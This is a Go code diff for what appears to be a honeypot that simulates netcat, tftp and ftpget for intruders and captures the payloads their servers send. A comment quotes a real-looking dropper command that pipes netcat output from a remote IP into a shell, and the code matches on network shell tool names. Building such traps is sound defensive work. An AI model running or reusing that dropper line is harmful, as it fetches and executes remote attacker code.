@@ -6,6 +6,7 @@ import (
 	"io"
 	"net"
 	"net/netip"
+	"os"
 	"path"
 	"strconv"
 	"strings"
@@ -32,6 +33,7 @@ const (
 	ncTotal     = 2 * time.Minute  // the longest a connection stays open
 	ncIdle      = 20 * time.Second // how long a silent server is waited on
 	ncMaxOutput = 1 << 20          // bytes of simulated output sent back
+	ncMaxInput  = 4 << 10          // bytes of nc's own input sent, enough for a request
 )
 
 // ncValueFlags are the nc options, across the OpenBSD, traditional, BusyBox,
@@ -133,35 +135,46 @@ func (c *ncCall) shortFlags(args []string, i int) (int, bool) {
 	return i, true
 }
 
-// isNetcat reports whether proc is an nc program.
-func isNetcat(proc *shell.Proc) bool {
-	switch portableBase(proc.Path) {
-	case "nc", "ncat", "netcat", "nc.openbsd", "nc.traditional":
-		return true
-	default:
-		return len(proc.Args) > 1 && portableBase(proc.Path) == "busybox" && portableBase(proc.Args[1]) == "nc"
+// netTool returns the name and arguments of the program in file run as argv,
+// looking through busybox to the applet.
+func netTool(file string, argv []string) (name string, args []string) {
+	if len(argv) == 0 {
+		return "", nil
 	}
+	name = portableBase(file)
+	if name != "busybox" {
+		return name, argv[1:]
+	}
+	if applet := portableBase(argv[0]); applet == "nc" || applet == "tftp" || applet == "ftpget" {
+		return applet, argv[1:] // run through a link
+	}
+	if len(argv) == 1 {
+		return name, nil
+	}
+	return portableBase(argv[1]), argv[2:]
 }
 
 // netcatHook is the shell's Netcat hook, and runs first for programs
-// without a native handler. It simulates nc connecting to an intruder's
+// without a native handler. It runs tftp and ftpget as downloadHook
+// describes, and simulates nc connecting to an intruder's
 // server, as droppers such as `nc 185.221.64.112 4545|sh` do. It really
 // connects, through the public-address guard, and sends nothing but
 // simulated output.
 //
-// Without -e, what the server sends is nc's output, so a following `| sh`
-// runs it in the simulated shell. With -e or -c, or when nc writes into a
+// Without -e, nc's input, if a pipe or file already holds it, goes to the
+// server first, such as a request for a payload. What the server sends is
+// nc's output, so a following `| sh` runs it in the simulated shell. With -e or -c, or when nc writes into a
 // named pipe that loops back into a shell, the commands the server sends
 // run in a simulated shell whose output goes back to the server. Either
 // way everything received is kept as a sample for Atomdrift. It reports
 // false for nc command lines it does not simulate.
 func (h *Holodeck) netcatHook(ctx context.Context, sess *store.Session, proc *shell.Proc) (int, bool) {
-	if !isNetcat(proc) {
-		return 0, false
+	name, args := netTool(proc.Path, proc.Args)
+	if name == "tftp" || name == "ftpget" {
+		return h.downloadHook(ctx, sess, proc, name, args)
 	}
-	args := proc.Args[1:]
-	if portableBase(proc.Path) == "busybox" {
-		args = args[1:]
+	if !isNetcatName(name) {
+		return 0, false
 	}
 	call, ok := parseNC(args)
 	if !ok {
@@ -180,6 +193,10 @@ func (h *Holodeck) netcatHook(ctx context.Context, sess *store.Session, proc *sh
 	}
 	if call.exec != "" || proc.StdoutFIFO() {
 		return proc.Subshell(strings.NewReader(""), conn, conn).RunStream(ctx, conn, nil), true
+	}
+	// A terminal's or client's input may never end, so it is not waited for.
+	if in, ok := proc.Stdin.(interface{ Len() int }); ok && in.Len() > 0 {
+		_, _ = io.Copy(conn, io.LimitReader(proc.Stdin, ncMaxInput)) //nolint:errcheck // Write reports no errors
 	}
 	_, _ = io.Copy(proc.Stdout, conn) //nolint:errcheck // a full pipe is not nc's to report
 	return 0, true
@@ -220,13 +237,19 @@ func (h *Holodeck) wireNet(sh *shell.Shell, sess *store.Session) {
 // errors read as strerror(3) does, for the program to print.
 func (h *Holodeck) openTCP(ctx context.Context, sid string, fsys *vfs.FS, tool, host, port string) (*tcpStream, error) {
 	address := net.JoinHostPort(host, port)
+	// The machine refuses a connection to itself at once.
+	ip, err := netip.ParseAddr(host)
+	local := host == "localhost" || err == nil && (ip.IsLoopback() || ip.IsUnspecified())
 	if h.net == nil {
 		klog.Infof("session[%s] %s address=%q outbound disabled", sid, tool, address)
 		fsys.RecordTransfer(vfs.Transfer{
 			Tool:   tool,
 			Target: address,
-			Status: "outbound disabled",
+			Status: vfs.OutboundDisabled,
 		})
+		if local {
+			return nil, errConnRefused
+		}
 		return nil, errConnTimedOut
 	}
 	start := time.Now()
@@ -236,7 +259,7 @@ func (h *Holodeck) openTCP(ctx context.Context, sid string, fsys *vfs.FS, tool, 
 		cancel()
 		klog.Infof("session[%s] %s address=%q connect failed: %v", sid, tool, address, err)
 		dialErr := errConnTimedOut
-		if errors.Is(err, syscall.ECONNREFUSED) {
+		if local || errors.Is(err, syscall.ECONNREFUSED) {
 			dialErr = errConnRefused
 		}
 		fsys.RecordTransfer(vfs.Transfer{
@@ -277,15 +300,23 @@ type tcpStream struct {
 	received  []byte
 	limit     int64
 	sent      int
+	end       string // why reading stopped, if not at the end of what the server sent
+	partial   bool   // the server was cut off while sending
 	closed    bool
 	onCapture func(string)
 }
 
 // Read reads what the server sends, reporting io.EOF once it closes, falls
-// silent, or has sent limit bytes.
+// silent, or has sent limit bytes. A server cut off by a lost connection or
+// by a limit here sent only part of its data; one that fell silent may just
+// not hang up after a whole file, so that is noted but not taken as a cut.
 func (t *tcpStream) Read(p []byte) (int, error) {
 	room := t.limit - int64(len(t.received))
-	if t.closed || room <= 0 {
+	if t.closed {
+		return 0, io.EOF
+	}
+	if room <= 0 {
+		t.end, t.partial = "size limit", true
 		return 0, io.EOF
 	}
 	if int64(len(p)) > room {
@@ -294,10 +325,18 @@ func (t *tcpStream) Read(p []byte) (int, error) {
 	_ = t.conn.SetReadDeadline(time.Now().Add(ncIdle)) //nolint:errcheck // a failed deadline ends in a read error
 	n, err := t.conn.Read(p)
 	t.received = append(t.received, p[:n]...)
-	if err != nil {
-		return n, io.EOF
+	switch {
+	case err == nil:
+		return n, nil
+	case errors.Is(err, io.EOF):
+	case errors.Is(err, os.ErrDeadlineExceeded):
+		t.end = "idle"
+	case errors.Is(err, net.ErrClosed):
+		t.end, t.partial = "session or time limit", true
+	default:
+		t.end, t.partial = "connection lost", true
 	}
-	return n, nil
+	return n, io.EOF
 }
 
 // Write sends simulated output to the server, dropping what is past
@@ -326,21 +365,26 @@ func (t *tcpStream) Close() error {
 	_ = t.conn.Close() //nolint:errcheck // best-effort close
 	remote := t.conn.RemoteAddr().String()
 	elapsed := time.Since(t.start)
-	klog.Infof("session[%s] %s address=%q remote=%s received=%dB sent=%dB duration=%s",
-		t.sid, t.tool, t.address, remote, len(t.received), t.sent, elapsed.Round(time.Millisecond))
+	klog.Infof("session[%s] %s address=%q remote=%s received=%dB sent=%dB duration=%s end=%q",
+		t.sid, t.tool, t.address, remote, len(t.received), t.sent, elapsed.Round(time.Millisecond), t.end)
 	t.fs.RecordTransfer(vfs.Transfer{
 		Tool:     t.tool,
 		Target:   t.address,
 		Received: int64(len(t.received)),
 		Sent:     int64(t.sent),
 		Duration: elapsed,
+		Status:   t.end,
 	})
 	host, port, err := net.SplitHostPort(remote)
 	if err != nil {
 		host, port, _ = net.SplitHostPort(t.address) //nolint:errcheck // address was joined from host and port
 	}
 	if len(t.received) > 0 {
-		t.fs.CaptureSample("/dev/tcp/"+host+"/"+port, "tcp://"+net.JoinHostPort(host, port), t.received)
+		capture := t.fs.CaptureSample
+		if t.partial {
+			capture = t.fs.CapturePartial
+		}
+		capture("/dev/tcp/"+host+"/"+port, "tcp://"+net.JoinHostPort(host, port), t.received)
 		if len(t.received) > minSampleBytes && t.onCapture != nil {
 			t.onCapture(t.address)
 		}
